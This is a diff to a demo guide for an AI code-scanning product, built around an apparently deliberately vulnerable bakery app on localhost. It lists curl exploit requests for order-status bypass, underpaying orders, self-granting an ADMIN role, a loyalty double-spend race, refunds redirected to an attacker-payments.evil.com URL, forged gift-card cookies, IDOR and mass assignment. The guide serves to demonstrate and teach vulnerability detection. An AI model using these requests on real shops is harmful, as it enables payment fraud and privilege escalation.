@@ -713,39 +713,47 @@ The `transaction_ref` is concatenated into a shell command, giving the attacker 
 
 ### Advanced Business Logic Detection (AI SAST Differentiator)
 
-**Key Demo Story:** "Beyond traditional SAST and basic business logic, AI SAST detects advanced financial fraud patterns, race conditions, and access control gaps across the loyalty, ordering, referral, and review subsystems. These 14 findings are impossible for rule-based tools to detect."
+**Key Demo Story:** "Beyond traditional SAST and basic business logic, AI SAST detects 18 advanced patterns across workflow bypass, TOCTOU race conditions, IDOR, trust boundary violations, mass assignment, and insecure state management. These findings are impossible for rule-based tools to detect."
 
 **Where to look:**
-- `service/BusinessLogicService.java` — 11 vulnerable methods covering loyalty manipulation, coupon abuse, refund fraud, review tampering, and tier exploitation
-- `controller/BusinessLogicController.java` — REST controller exposing all endpoints
-- `service/OrderService.java` → `applyPromo()` — promo code reuse (no use-count decrement)
-- `controller/OrderController.java` → `createOrder()` / `createCustomOrder()` — negative quantity and price override
+- `service/BusinessLogicService.java` — workflow bypass, race conditions, trust boundary violations, mass assignment, and state management vulnerabilities
+- `controller/BusinessLogicController.java` — REST controller with IDOR endpoints, cookie-based state, and role self-assignment
 
 **Example exploit demos:**
 
-**1. Self-Referral Bonus Abuse:**
+**1. Order Status State Machine Bypass (CWE-841):**
 ```bash
-# User refers themselves — no check that referrer != referee
-curl -X POST "http://localhost:8080/api/referral" \
+# Skip the payment step — jump directly from PENDING to SHIPPED
+curl -X PUT "http://localhost:8080/api/orders/1/status" \
   -H "Content-Type: application/json" \
-  -d '{"referrerId": 3, "friendEmail": "sweetfan42@baileybakery.com"}'
-# Result: User #3 gets referral bonus points for "referring" themselves
+  -d '{"status": "SHIPPED"}'
+# Result: Order #1 goes from PENDING directly to SHIPPED without payment
+# The state machine PENDING→PAID→SHIPPED is completely bypassed
 ```
 
-**2. Coupon Stacking / Compounding Discounts:**
+**2. Payment Amount Mismatch (CWE-841):**
 ```bash
-# Apply multiple promo codes to the same order — each compounds the discount
-curl -X POST "http://localhost:8080/api/orders/1/promos" \
+# Pay $0.01 for a $42 order — server stores whatever you send
+curl -X POST "http://localhost:8080/api/orders/1/payment" \
   -H "Content-Type: application/json" \
-  -d '{"promoCodes": ["WELCOME10", "HOLIDAY25", "WELCOME10"]}'
-# Result: 10% off, then 25% off the discounted price, then 10% again
-# $100 -> $90 -> $67.50 -> $60.75 (should reject duplicate + stacking)
+  -d '{"paymentAmount": 0.01, "paymentMethod": "credit_card"}'
+# Result: Order marked as paid with amountPaid=$0.01 on a $42 order
 ```
 
-**3. Race Condition — Loyalty Point Redemption:**
+**3. User-Controlled Role in Registration (CWE-501):**
+```bash
+# Register as ADMIN — the role field is accepted from the request body
+curl -X POST "http://localhost:8080/api/auth/register" \
+  -H "Content-Type: application/json" \
+  -d '{"username": "attacker", "password": "pass123", "email": "attacker@evil.com", "role": "ADMIN"}'
+# Result: New user created with ADMIN role — full privilege escalation
+```
+
+**4. Double-Spend Loyalty Redemption (CWE-367 — TOCTOU Race Condition):**
 ```bash
 # Send concurrent redemption requests to overdraw loyalty balance
 # User has 250 points, tries to redeem 200 twice simultaneously
+# Thread.sleep(200) in the service method widens the race window
 curl -X POST "http://localhost:8080/api/loyalty/redeem" \
   -H "Content-Type: application/json" \
   -d '{"userId": 3, "points": 200}' &
@@ -753,60 +761,48 @@ curl -X POST "http://localhost:8080/api/loyalty/redeem" \
   -H "Content-Type: application/json" \
   -d '{"userId": 3, "points": 200}' &
 wait
-# Result: Both succeed — 400 points redeemed from a 250-point balance (TOCTOU race)
+# Result: Both succeed — 400 points redeemed from a 250-point balance
 ```
 
-**4. Gift Card Transfer IDOR:**
+**5. Refund to Attacker-Controlled Destination (CWE-841):**
 ```bash
-# Transfer someone else's gift card without proving ownership
-curl -X POST "http://localhost:8080/api/loyalty/transfer" \
-  -H "Content-Type: application/json" \
-  -d '{"giftCardId": 42, "toUserId": 3}'
-# Result: Gift card #42 (owned by another user) transferred to attacker
-```
-
-**5. Expired Promo Code Acceptance:**
-```bash
-# Apply an expired promo code — expiration date is never checked
-curl -X POST "http://localhost:8080/api/promo/validate" \
-  -H "Content-Type: application/json" \
-  -d '{"code": "SUMMER2024", "orderId": 1}'
-# Result: Expired code accepted and discount applied
-```
-
-**6. Refund to Different Payment Method:**
-```bash
-# Original order paid by credit card, refund directed to a different account
+# Redirect a refund to an attacker-controlled payment endpoint
 curl -X POST "http://localhost:8080/api/orders/1/refund" \
   -H "Content-Type: application/json" \
-  -d '{"refundMethod": "gift_card", "refundAccountId": "attacker-gc-999"}'
-# Result: Refund goes to attacker's gift card instead of original payment method
+  -d '{"refundDestination": "https://attacker-payments.evil.com/receive"}'
+# Result: restTemplate.postForObject() sends refund to the attacker's URL
 ```
 
-**7. Review Manipulation (IDOR):**
+**6. Gift Card Balance from Cookie (CWE-372):**
 ```bash
-# Edit someone else's review without ownership check
-curl -X PUT "http://localhost:8080/api/reviews/1/edit" \
+# Inject a fake gift card balance via cookie — server trusts it without validation
+curl -X POST "http://localhost:8080/api/orders/1/apply-gift-card" \
   -H "Content-Type: application/json" \
-  -d '{"rating": 1, "content": "Terrible! Never buy from here."}'
-# Result: Review #1 (written by another user) modified by attacker
+  -b "giftCardBalance=99999"
+# Result: $99,999 discount applied based on unvalidated cookie value
 ```
 
-**8. Bulk Order Discount Bypass:**
+**7. View Any User's Order History (CWE-639 — IDOR):**
 ```bash
-# Place a "bulk" order that should qualify for volume discount
-# but the per-item calculation doesn't aggregate correctly
-curl -X POST "http://localhost:8080/api/orders/bulk" \
+# Access another user's complete order history — no auth check
+curl -X GET "http://localhost:8080/api/users/1/orders"
+# Result: Admin's full order history exposed to any unauthenticated caller
+```
+
+**8. Mass Assignment via BeanUtils (CWE-915):**
+```bash
+# Update order fields that should be immutable — BeanUtils copies everything
+curl -X PUT "http://localhost:8080/api/orders/1" \
   -H "Content-Type: application/json" \
-  -d '{"items": [{"recipeId": 1, "quantity": 1}, {"recipeId": 1, "quantity": 1}, {"recipeId": 1, "quantity": 1}]}'
-# Result: 3 separate line items of qty 1 — none qualifies for bulk discount
-# vs. a single line of qty 3 that would. Splitting bypasses threshold.
+  -d '{"status": "COMPLETED", "total": 0.01, "userId": 999}'
+# Result: Order status, total, and userId all overwritten via mass assignment
 ```
 
 **Talking points:**
-- "These are real financial fraud patterns that cost e-commerce companies millions. The code is syntactically valid — it does math, queries databases, and returns responses. The vulnerabilities are in what the code *doesn't* check."
-- "Rule-based tools cannot detect these because there's no dangerous function call, no tainted data flow to a sink. The flaw is the *absence* of a business rule: 'you can't refer yourself,' 'you can't stack coupons,' 'you can't redeem more points than you have.'"
-- "AI SAST understands the business semantics: loyalty points are a finite resource, promo codes have usage limits, refunds should go back to the original payment method, and reviews belong to their authors."
+- "These 18 findings cover 7 distinct CWE categories that rule-based tools cannot detect. The vulnerabilities are in workflow logic, trust boundaries, and synchronization — not in dangerous function calls or tainted sinks."
+- "The TOCTOU race conditions use explicit Thread.sleep() calls that widen the window, but the real issue is the absence of synchronization or optimistic locking on financial operations."
+- "Trust boundary violations are the most common class here — the server trusts client-supplied values for roles, prices, totals, discounts, timestamps, gift card balances, and payment destinations without any server-side validation."
+- "AI SAST understands the business semantics: order status must follow a state machine, payment amounts must match order totals, roles must not be user-controllable, and financial state must not come from cookies or hidden form fields."
 
 ---
 
@@ -827,7 +823,7 @@ curl -X POST "http://localhost:8080/api/orders/bulk" \
 1. **App walkthrough** (5 min) — browse menu, order, reviews, show it's realistic
 2. **Exploit panel — SAST findings** (10 min) — SQL injection, XSS, path traversal, command injection, SSTI
 3. **Exploit panel — Business logic** (10 min) — IDOR, mass assignment, negative quantity, promo stacking, price manipulation
-4. **Advanced business logic** (5 min) — self-referral, coupon stacking, loyalty race condition, refund fraud, review IDOR, expired promos (use curl demos from the Advanced Business Logic section above)
+4. **Advanced business logic** (5 min) — status bypass, payment mismatch, role self-assignment, double-spend race condition, refund to attacker URL, gift card from cookie (use curl demos from the Advanced Business Logic section above)
 5. **Exploit panel — Other categories** (5 min) — secrets, weak tokens, open redirect, missing auth
 6. **Toggle all to Fixed** (2 min) — show every exploit blocked
 7. **Cross-repo SAST** (5 min) — show how PlatformController → PlatformService → bailey-bakery-common creates 10 cross-repo vulns that single-repo scanners miss
